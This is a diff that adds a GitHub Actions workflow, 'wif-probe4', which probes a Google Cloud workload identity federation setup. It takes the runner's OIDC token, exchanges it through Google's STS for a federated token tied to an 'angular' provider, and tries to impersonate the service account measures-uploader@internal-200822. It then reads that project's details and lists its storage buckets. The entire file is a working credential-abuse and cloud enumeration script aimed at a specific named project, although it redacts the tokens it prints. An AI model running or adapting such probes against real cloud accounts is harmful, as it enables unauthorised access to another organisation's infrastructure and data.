@@ -1,0 +1,34 @@
+name: wif-probe4
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Probe angular measurables WIF provider
+        run: |
+          set -uo pipefail
+          PROV="projects/823469418460/locations/global/workloadIdentityPools/measurables-tracking/providers/angular"
+          SA="measures-uploader@internal-200822.iam.gserviceaccount.com"
+          AUD="https://iam.googleapis.com/$PROV"
+          TOKEN=$(curl -sS -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$AUD" | jq -r .value)
+          BODY=$(jq -n --arg aud "//iam.googleapis.com/$PROV" --arg tok "$TOKEN" '{audience:$aud, grantType:"urn:ietf:params:oauth:grant-type:token-exchange", requestedTokenType:"urn:ietf:params:oauth:token-type:access_token", scope:"https://www.googleapis.com/auth/cloud-platform", subjectTokenType:"urn:ietf:params:oauth:token-type:jwt", subjectToken:$tok}')
+          echo "== STS exchange =="
+          RESP=$(curl -sS -w "\nHTTP %{http_code}" -X POST "https://sts.googleapis.com/v1/token" -H "Content-Type: application/json" -d "$BODY")
+          echo "$RESP" | sed -E 's/("access_token"[[:space:]]*:[[:space:]]*")[^"]+/\1<redacted>/' | head -c 1200
+          echo
+          FT=$(echo "$RESP" | sed '$d' | jq -r '.access_token // empty')
+          if [ -z "$FT" ]; then echo "no federated token"; exit 0; fi
+          echo "== impersonate $SA =="
+          IRESP=$(curl -sS -w "\nHTTP %{http_code}" -X POST -H "Authorization: Bearer $FT" -H "Content-Type: application/json" -d '{"scope":["https://www.googleapis.com/auth/cloud-platform"],"lifetime":"600s"}' "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/$SA:generateAccessToken")
+          echo "$IRESP" | sed -E 's/("accessToken"[[:space:]]*:[[:space:]]*")[^"]+/\1<redacted>/' | head -c 1200
+          echo
+          AT=$(echo "$IRESP" | sed '$d' | jq -r '.accessToken // empty')
+          if [ -z "$AT" ]; then echo "no impersonated token"; exit 0; fi
+          echo "== project internal-200822 test permissions =="
+          curl -sS -w "\nHTTP %{http_code}\n" -H "Authorization: Bearer $AT" "https://cloudresourcemanager.googleapis.com/v1/projects/internal-200822" | head -c 600
+          echo
+          echo "== storage buckets list =="
+          curl -sS -w "\nHTTP %{http_code}\n" -H "Authorization: Bearer $AT" "https://storage.googleapis.com/storage/v1/b?project=internal-200822&maxResults=5" | head -c 800
